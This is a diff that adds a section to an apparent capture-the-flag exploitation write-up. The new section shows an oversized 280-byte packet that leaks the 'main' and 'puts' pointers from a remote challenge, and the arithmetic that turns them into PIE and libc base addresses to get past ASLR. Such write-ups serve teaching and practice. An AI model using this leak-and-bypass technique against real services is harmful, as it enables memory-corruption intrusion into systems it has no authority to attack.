@@ -239,6 +239,65 @@ Our return address overwrite offset is:
 offset = 136
 ```
 
+## 5. Step One - Leak PIE and libc Addresses
+
+Connect to the remote challenge and select option 1.
+
+Send a 280-byte packet:
+
+```
+b'A' * 280
+```
+
+The program stores only 256 bytes but reports 280 bytes.
+
+The leaked data layout:
+
+|Offset|Content|
+|---|---|
+|0–255|Packet data|
+|256–263|`main` pointer|
+|264–271|`puts` pointer|
+|272–279|Additional adjacent memory|
+
+Extract the pointers:
+
+```
+main_leak = u64(data[256:264])
+puts_leak = u64(data[264:272])
+```
+
+### Calculate PIE Base
+
+The `main` offset is:
+
+```
+0x17f0
+```
+
+Therefore:
+
+```
+pie_base = main_leak - 0x17f0
+```
+
+### Calculate libc Base
+
+The bundled libc contains `puts` at:
+
+```
+0x87cc0
+```
+
+Therefore:
+
+```
+libc_base = puts_leak - 0x87cc0
+```
+
+These calculations bypass PIE and libc ASLR.
+
+
 
 
 
